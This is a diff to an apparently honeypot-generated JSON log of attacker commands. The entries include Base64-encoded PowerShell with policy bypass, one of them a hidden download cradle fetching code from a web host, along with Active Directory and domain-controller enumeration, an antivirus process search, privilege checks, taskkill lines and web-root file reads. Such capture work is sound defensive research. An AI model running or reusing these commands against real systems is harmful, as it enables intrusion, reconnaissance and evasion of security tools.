+      "command": "powershell -nop -ep bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnAAoAJABkAG8AbQA9ACQAZQBuAHYAOgBVAFMARQBSAEQATgBTAEQATwBNAEEASQBOAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAEQATwBNAD0AJABkAG8AbQAgAFUAUwBFAFIAPQAkAGUAbgB2ADoAVQBTAEUAUgBOAEEATQBFACAASABPAFMAVAA9ACQAZQBuAHYAOgBDAE8ATQBQAFUAVABFAFIATgBBAE0ARQAiAAoAJABkAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ARABpAHIAZQBjAHQAbwByAHkAUwBlAHIAdgBpAGMAZQBzAC4ARABpAHIAZQBjAHQAbwByAHkARQBuAHQAcgB5ACgAIgBMAEQAQQBQADoALwAvACQAZABvAG0AIgApAAoAJABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ARABpAHIAZQBjAHQAbwByAHkAUwBlAHIAdgBpAGMAZQBzAC4ARABpAHIAZQBjAHQAbwByAHkAUwBlAGEAcgBjAGgAZQByACgAJABkACkACgAkAHMALgBGAGkAbAB0AGUAcgA9ACcAKABvAGIAagBlAGMAdABDAGwAYQBzAHMAPQBjAG8AbQBwAHUAdABlAHIAKQAnADsAIAAkAHMALgBQAGEAZwBlAFMAaQB6AGUAPQAxADAAMAAwAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACIAQwBPAE0AUABVAFQARQBSAFMAPQAiACAAKwAgACQAcwAuAEYAaQBuAGQAQQBsAGwAKAApAC4AQwBvAHUAbgB0ACkACgAkAHMALgBGAGkAbAB0AGUAcgA9ACcAKABvAGIAagBlAGMAdABDAGwAYQBzAHMAPQB1AHMAZQByACkAJwA7ACAAJABzAC4AUABhAGcAZQBTAGkAegBlAD0AMQAwADAAMAAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAiAFUAUwBFAFIAUwA9ACIAIAArACAAJABzAC4ARgBpAG4AZABBAGwAbAAoACkALgBDAG8AdQBuAHQAKQAKACQAcwAuAEYAaQBsAHQAZQByAD0AJwAoAG8AYgBqAGUAYwB0AEMAbABhAHMAcwA9AGcAcgBvAHUAcAApACcAOwAgACQAcwAuAFAAYQBnAGUAUwBpAHoAZQA9ADEAMAAwADAACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAIgBHAFIATwBVAFAAUwA9ACIAIAArACAAJABzAC4ARgBpAG4AZABBAGwAbAAoACkALgBDAG8AdQBuAHQAKQAKACQAbwA9ACgATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ARABpAHIAZQBjAHQAbwByAHkAUwBlAHIAdgBpAGMAZQBzAC4ARABpAHIAZQBjAHQAbwByAHkAUwBlAGEAcgBjAGgAZQByACgAJABkACwAJwAoAG8AYgBqAGUAYwB0AEMAbABhAHMAcwA9AGQAbwBtAGEAaQBuACkAJwAsAEAAKAAnAG4AYQBtAGUAJwAsACcAZABlAHMAYwByAGkAcAB0AGkAbwBuACcALAAnAHcAaABlAG4AQwByAGUAYQB0AGUAZAAnACkAKQApAC4ARgBpAG4AZABPAG4AZQAoACkACgBpAGYAKAAkAG8AKQB7ACAAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACIARABPAE0ATwBCAEoAPQAiACAAKwAgACQAbwAuAFAAcgBvAHAAZQByAHQAaQBlAHMAWwAnAG4AYQBtAGUAJwBdAFsAMABdACAAKwAgACIAIAB8ACAAIgAgACsAIAAkAG8ALgBQAHIAbwBwAGUAcgB0AGkAZQBzAFsAJwBkAGUAcwBjAHIAaQBwAHQAaQBvAG4AJwBdAFsAMABdACAAKwAgACIAIAB8ACAAIgAgACsAIAAkAG8ALgBQAHIAbwBwAGUAcgB0AGkAZQBzAFsAJwB3AGgAZQBuAGMAcgBlAGEAdABlAGQAJwBdAFsAMABdACkAIAB9AAoAJABzAC4ARgBpAGwAdABlAHIAPQAnACgAJgAoAG8AYgBqAGUAYwB0AEMAbABhAHMAcwA9AGcAcgBvAHUAcAApACgAYwBuAD0ARABvAG0AYQBpAG4AIABBAGQAbQBpAG4AcwApACkAJwAKACQAZwA9ACQAcwAuAEYAaQBuAGQATwBuAGUAKAApAAoAaQBmACgAJABnACkAewAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAiAEQAQQA9ACIAIAArACAAKAAoACQAZwAuAFAAcgBvAHAAZQByAHQAaQBlAHMAWwAnAG0AZQBtAGIAZQByACcAXQAgAHwAIABGAG8AcgBFAGEAYwBoAC0ATwBiAGoAZQBjAHQAIAB7ACAAKAAkAF8AIAAtAHMAcABsAGkAdAAgACcALAAnACkAWwAwAF0AIAB9ACkAIAAtAGoAbwBpAG4AIAAnADsAJwApACkAIAB9AAoAJABzAC4ARgBpAGwAdABlAHIAPQAnACgAJgAoAG8AYgBqAGUAYwB0AEMAbABhAHMAcwA9AGMAbwBtAHAAdQB0AGUAcgApACgAdQBzAGUAcgBBAGMAYwBvAHUAbgB0AEMAbwBuAHQAcgBvAGwAOgAxAC4AMgAuADgANAAwAC4AMQAxADMANQA1ADYALgAxAC4ANAAuADgAMAAzADoAPQA4ADEAOQAyACkAKQAnADsAIAAkAHMALgBQAGEAZwBlA …",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -ep bypass -EncodedCommand JABoAG8AcwB0AG4AYQBtAGUA",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -ep bypass -en JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnAAoAJABkAG8AbQA9ACQAZQBuAHYAOgBVAFMARQBSAEQATgBTAEQATwBNAEEASQBOAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAiAEQATwBNAD0AJABkAG8AbQAgAFUAUwBFAFIAPQAkAGUAbgB2ADoAVQBTAEUAUgBOAEEATQBFACAASABPAFMAVAA9ACQAZQBuAHYAOgBDAE8ATQBQAFUAVABFAFIATgBBAE0ARQAiAAoAJABkAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ARABpAHIAZQBjAHQAbwByAHkAUwBlAHIAdgBpAGMAZQBzAC4ARABpAHIAZQBjAHQAbwByAHkARQBuAHQAcgB5ACgAIgBMAEQAQQBQADoALwAvACQAZABvAG0AIgApAAoAJABzAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ARABpAHIAZQBjAHQAbwByAHkAUwBlAHIAdgBpAGMAZQBzAC4ARABpAHIAZQBjAHQAbwByAHkAUwBlAGEAcgBjAGgAZQByACgAJABkACkACgAkAHMALgBGAGkAbAB0AGUAcgA9ACcAKABvAGIAagBlAGMAdABDAGwAYQBzAHMAPQBjAG8AbQBwAHUAdABlAHIAKQAnADsAIAAkAHMALgBQAGEAZwBlAFMAaQB6AGUAPQAxADAAMAAwAAoAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACIAQwBPAE0AUABVAFQARQBSAFMAPQAiACAAKwAgACQAcwAuAEYAaQBuAGQAQQBsAGwAKAApAC4AQwBvAHUAbgB0ACkACgAkAHMALgBGAGkAbAB0AGUAcgA9ACcAKABvAGIAagBlAGMAdABDAGwAYQBzAHMAPQB1AHMAZQByACkAJwA7ACAAJABzAC4AUABhAGcAZQBTAGkAegBlAD0AMQAwADAAMAAKAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAiAFUAUwBFAFIAUwA9ACIAIAArACAAJABzAC4ARgBpAG4AZABBAGwAbAAoACkALgBDAG8AdQBuAHQAKQAKACQAcwAuAEYAaQBsAHQAZQByAD0AJwAoAG8AYgBqAGUAYwB0AEMAbABhAHMAcwA9AGcAcgBvAHUAcAApACcAOwAgACQAcwAuAFAAYQBnAGUAUwBpAHoAZQA9ADEAMAAwADAACgBXAHIAaQB0AGUALQBPAHUAdABwAHUAdAAgACgAIgBHAFIATwBVAFAAUwA9ACIAIAArACAAJABzAC4ARgBpAG4AZABBAGwAbAAoACkALgBDAG8AdQBuAHQAKQAKACQAbwA9ACgATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ARABpAHIAZQBjAHQAbwByAHkAUwBlAHIAdgBpAGMAZQBzAC4ARABpAHIAZQBjAHQAbwByAHkAUwBlAGEAcgBjAGgAZQByACgAJABkACwAJwAoAG8AYgBqAGUAYwB0AEMAbABhAHMAcwA9AGQAbwBtAGEAaQBuACkAJwAsAEAAKAAnAG4AYQBtAGUAJwAsACcAZABlAHMAYwByAGkAcAB0AGkAbwBuACcALAAnAHcAaABlAG4AQwByAGUAYQB0AGUAZAAnACkAKQApAC4ARgBpAG4AZABPAG4AZQAoACkACgBpAGYAKAAkAG8AKQB7ACAAVwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAoACIARABPAE0ATwBCAEoAPQAiACAAKwAgACQAbwAuAFAAcgBvAHAAZQByAHQAaQBlAHMAWwAnAG4AYQBtAGUAJwBdAFsAMABdACAAKwAgACIAIAB8ACAAIgAgACsAIAAkAG8ALgBQAHIAbwBwAGUAcgB0AGkAZQBzAFsAJwBkAGUAcwBjAHIAaQBwAHQAaQBvAG4AJwBdAFsAMABdACAAKwAgACIAIAB8ACAAIgAgACsAIAAkAG8ALgBQAHIAbwBwAGUAcgB0AGkAZQBzAFsAJwB3AGgAZQBuAGMAcgBlAGEAdABlAGQAJwBdAFsAMABdACkAIAB9AAoAJABzAC4ARgBpAGwAdABlAHIAPQAnACgAJgAoAG8AYgBqAGUAYwB0AEMAbABhAHMAcwA9AGcAcgBvAHUAcAApACgAYwBuAD0ARABvAG0AYQBpAG4AIABBAGQAbQBpAG4AcwApACkAJwAKACQAZwA9ACQAcwAuAEYAaQBuAGQATwBuAGUAKAApAAoAaQBmACgAJABnACkAewAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAiAEQAQQA9ACIAIAArACAAKAAoACQAZwAuAFAAcgBvAHAAZQByAHQAaQBlAHMAWwAnAG0AZQBtAGIAZQByACcAXQAgAHwAIABGAG8AcgBFAGEAYwBoAC0ATwBiAGoAZQBjAHQAIAB7ACAAKAAkAF8AIAAtAHMAcABsAGkAdAAgACcALAAnACkAWwAwAF0AIAB9ACkAIAAtAGoAbwBpAG4AIAAnADsAJwApACkAIAB9AAoAJABzAC4ARgBpAGwAdABlAHIAPQAnACgAJgAoAG8AYgBqAGUAYwB0AEMAbABhAHMAcwA9AGMAbwBtAHAAdQB0AGUAcgApACgAdQBzAGUAcgBBAGMAYwBvAHUAbgB0AEMAbwBuAHQAcgBvAGwAOgAxAC4AMgAuADgANAAwAC4AMQAxADMANQA1ADYALgAxAC4ANAAuADgAMAAzADoAPQA4ADEAOQAyACkAKQAnADsAIAAkAHMALgBQAGEAZwBlAFMAaQB6AGUAP …",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -ep bypass -en JABoAG8AcwB0AG4AYQBtAGUA",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -ep bypass -en JEVycm9yQWN0aW9uUHJlZmVyZW5jZT0nU2lsZW50bHlDb250aW51ZScKJGRvbT0kZW52OlVTRVJETlNET01BSU4KV3JpdGUtT3V0cHV0ICJET009JGRvbSBVU0VSPSRlbnY6VVNFUk5BTUUgSE9TVD0kZW52OkNPTVBVVEVSTkFNRSIKJGQ9TmV3LU9iamVjdCBTeXN0ZW0uRGlyZWN0b3J5U2VydmljZXMuRGlyZWN0b3J5RW50cnkoIkxEQVA6Ly8kZG9tIikKJHM9TmV3LU9iamVjdCBTeXN0ZW0uRGlyZWN0b3J5U2VydmljZXMuRGlyZWN0b3J5U2VhcmNoZXIoJGQpCiRzLkZpbHRlcj0nKG9iamVjdENsYXNzPWNvbXB1dGVyKSc7ICRzLlBhZ2VTaXplPTEwMDAKV3JpdGUtT3V0cHV0ICgiQ09NUFVURVJTPSIgKyAkcy5GaW5kQWxsKCkuQ291bnQpCiRzLkZpbHRlcj0nKG9iamVjdENsYXNzPXVzZXIpJzsgJHMuUGFnZVNpemU9MTAwMApXcml0ZS1PdXRwdXQgKCJVU0VSUz0iICsgJHMuRmluZEFsbCgpLkNvdW50KQokcy5GaWx0ZXI9JyhvYmplY3RDbGFzcz1ncm91cCknOyAkcy5QYWdlU2l6ZT0xMDAwCldyaXRlLU91dHB1dCAoIkdST1VQUz0iICsgJHMuRmluZEFsbCgpLkNvdW50KQokbz0oTmV3LU9iamVjdCBTeXN0ZW0uRGlyZWN0b3J5U2VydmljZXMuRGlyZWN0b3J5U2VhcmNoZXIoJGQsJyhvYmplY3RDbGFzcz1kb21haW4pJyxAKCduYW1lJywnZGVzY3JpcHRpb24nLCd3aGVuQ3JlYXRlZCcpKSkuRmluZE9uZSgpCmlmKCRvKXsgV3JpdGUtT3V0cHV0ICgiRE9NT0JKPSIgKyAkby5Qcm9wZXJ0aWVzWyduYW1lJ11bMF0gKyAiIHwgIiArICRvLlByb3BlcnRpZXNbJ2Rlc2NyaXB0aW9uJ11bMF0gKyAiIHwgIiArICRvLlByb3BlcnRpZXNbJ3doZW5jcmVhdGVkJ11bMF0pIH0KJHMuRmlsdGVyPScoJihvYmplY3RDbGFzcz1ncm91cCkoY249RG9tYWluIEFkbWlucykpJwokZz0kcy5GaW5kT25lKCkKaWYoJGcpeyBXcml0ZS1PdXRwdXQgKCJEQT0iICsgKCgkZy5Qcm9wZXJ0aWVzWydtZW1iZXInXSB8IEZvckVhY2gtT2JqZWN0IHsgKCRfIC1zcGxpdCAnLCcpWzBdIH0pIC1qb2luICc7JykpIH0KJHMuRmlsdGVyPScoJihvYmplY3RDbGFzcz1jb21wdXRlcikodXNlckFjY291bnRDb250cm9sOjEuMi44NDAuMTEzNTU2LjEuNC44MDM6PTgxOTIpKSc7ICRzLlBhZ2VTaXplPTEwMApXcml0ZS1PdXRwdXQgKCJEQ1M9IiArICgoKCRzLkZpbmRBbGwoKSkgfCBGb3JFYWNoLU9iamVjdCB7ICRfLlByb3BlcnRpZXNbJ25hbWUnXVswXSB9KSAtam9pbiAnLCcpKQokZGwgPSBubHRlc3QgL2RzZ2V0ZGM6JGRvbQokZGNpcCA9ICgoJGRsIHwgV2hlcmUtT2JqZWN0IHsgJF8gLW1hdGNoICdBZGRyZXNzJyB9KSAtc3BsaXQgJzonKVsxXQppZigkZGNpcCl7ICRkY2lwPSRkY2lwLlRyaW0oKS5UcmltKCdcJykgfSBlbHNlIHsgJGRjaXA9JGRvbSB9CldyaXRlLU91dHB1dCAiRENJUD0kZGNpcCIKZm9yZWFjaCgkcCBpbiAzODksNDQ1LDU5ODUsMzM4OSw4OCwxMzkpeyAkdD1OZXctT2JqZWN0IE5ldC5Tb2NrZXRzLlRjcENsaWVudDsgJHI9JHQuQmVnaW5Db25uZWN0KCRkY2lwLCRwLCRudWxsLCRudWxsKTsgaWYoJHIuQXN5bmNXYWl0SGFuZGxlLldhaXRPbmUoMTUwMCkpeyBXcml0ZS1PdXRwdXQgIlRDUCAkcCBPUEVOIiB9IGVsc2UgeyBXcml0ZS1PdXRwdXQgIlRDUCAkcCBjbG9zZWQiIH07ICR0LkNsb3NlKCkgfQokcy5GaWx0ZXI9JygmKG9iamVjdENsYXNzPXVzZXIpKHRpdGxlPSopKSc7ICRzLlBhZ2VTaXplPTIwCiR0aXRsZXM9JHMuRmluZEFsbCgpIHwgU2VsZWN0LU9iamVjdCAtRmlyc3QgMTIgfCBGb3JFYWNoLU9iamVjdCB7ICRfLlByb3BlcnRpZXNbJ3RpdGxlJ11bMF0gfQpXcml0ZS1PdXRwdXQgKCJUSVRMRVM9IiArICgkdGl0bGVzIC1qb2luICc7ICcpKQokcy5GaWx0ZXI9JygmKG9iamVjdENsYXNzPWdyb3VwKShkZXNjcmlwdGlvbj0qKSknOyAk",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell -nop -w hidden -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwBpAGwAZQBuAHQAbAB5AEMAbwBuAHQAaQBuAHUAZQAnADsAJAB1AD0AJwBoAHQAdABwADoALwAv\u003choneypot\u003eQAnADsAdAByAHkAewAkAHcAPQBbAEEAYwB0AGkAdgBhAHQAbwByAF0AOgA6AEMAcgBlAGEAdABlAEkAbgBzAHQAYQBuAGMAZQAoAFsAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0AF0AKQA7ACQAcwA9ACQAdwAuAEQAbwB3AG4AbABvAGEAZABTAHQAcgBpAG4AZwAoACcAaAB0AHQAcAA6AC8ALwAx",
       "category": "other",
       "times_seen": 1,
@@ -81833,6 +83552,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell \\System.Collections.Hashtable.PSVersion.ToString()",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -82907,7 +84635,7 @@
       "answered_by": "canned"
     },
     {
-      "command": "taskkill /F /PID 10532 \u003enul 2\u003e\u00261",
+      "command": "taskkill /F /PID 11168 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -82961,6 +84689,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 7508 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 7560 /PID 9648 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -82980,6 +84717,24 @@
     },
     {
       "command": "taskkill /F /PID 8388 /PID 6700 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /F /PID 8452 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /F /PID 9356 /PID 6100 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -83069,6 +84824,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /f /im w1a5b9.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /f /im w1a806.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -83114,15 +84878,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "taskkill /f /im w267f1.exe \u003enul 2\u003e\u00261",
-      "category": "other",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
       "command": "taskkill /f /im w2c13d.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -83159,6 +84914,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /f /im w3bda9.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /f /im w3caa6.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -83169,6 +84933,15 @@
     },
     {
       "command": "taskkill /f /im w3dfea.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /f /im w4b215.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -83241,15 +85014,6 @@
     },
     {
       "command": "taskkill /f /im w73744.exe \u003enul 2\u003e\u00261",
-      "category": "other",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
-      "command": "taskkill /f /im w7736f.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -83348,6 +85112,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /f /im wb7d68.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /f /im wc2159.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /f /im wc34f7.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -83402,6 +85184,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /f /im wf8495.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /f /im wfae52.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -83418,6 +85209,15 @@
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-24",
       "answered_by": "canned"
+    },
+    {
+      "command": "tasklist/findstr /i \"MsMpEng ekrn avp CSFalcon Cylance Sentinel V3Svc QQPCMgr ZA\"",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "llm"
     },
     {
       "command": "type \"C:\\inetpub\\wwwroot\\_wp379z4.txt\" \u003e C:\\Windows\\Temp\\nms201671.txt 2\u003e\u00261",
@@ -83555,6 +85355,150 @@
       "answered_by": "canned"
     },
     {
+      "command": "type C:\\inetpub\\wwwroot\\ping.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\s?.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\w.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\z10.ps1",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\z11.ps1",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\z2.ps1",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\z5.ps1",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\z9.ps1",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\zd.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\zd2.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\zd3.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\zd4.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\zd5.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\zd6.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\zerr.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\zo.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "type \\\\DEN-FS-01.\u003choneypot\u003e\\Backup\\robocopy.log \u003e C:\\Windows\\Temp\\o_u6i78x.txt 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -83609,6 +85553,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "whoami /priv",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "whoami /priv | findstr /i Impersonate",
       "category": "discovery",
       "times_seen": 1,
@@ -83633,6 +85586,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
+      "command": "wmic computersystem get domain,name /value",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -84846,9 +86808,17 @@
     {
       "path": "C:\\inetpub\\wwwroot",
       "kind": "web roots (listed)",
-      "times_requested": 32,
+      "times_requested": 35,
       "distinct_sources": 1,
       "first_seen": "2026-12-15",
+      "last_seen": "2026-12-27"
+    },
+    {
+      "path": "C:\\inetpub\\wwwroot\\",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
       "last_seen": "2026-12-27"
     },
     {
@@ -84900,6 +86870,14 @@
       "last_seen": "2026-12-23"
     },
     {
+      "path": "C:\\inetpub\\wwwroot\\\\\\",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27"
+    },
+    {
       "path": "C:\\inetpub\\wwwroot\\_wp379z4.txt",
       "kind": "web roots (listed)",
       "times_requested": 4,
@@ -84930,6 +86908,14 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26"
+    },
+    {
+      "path": "C:\\inetpub\\wwwroot\\_wstest.txt",
+      "kind": "web roots (listed)",
+      "times_requested": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
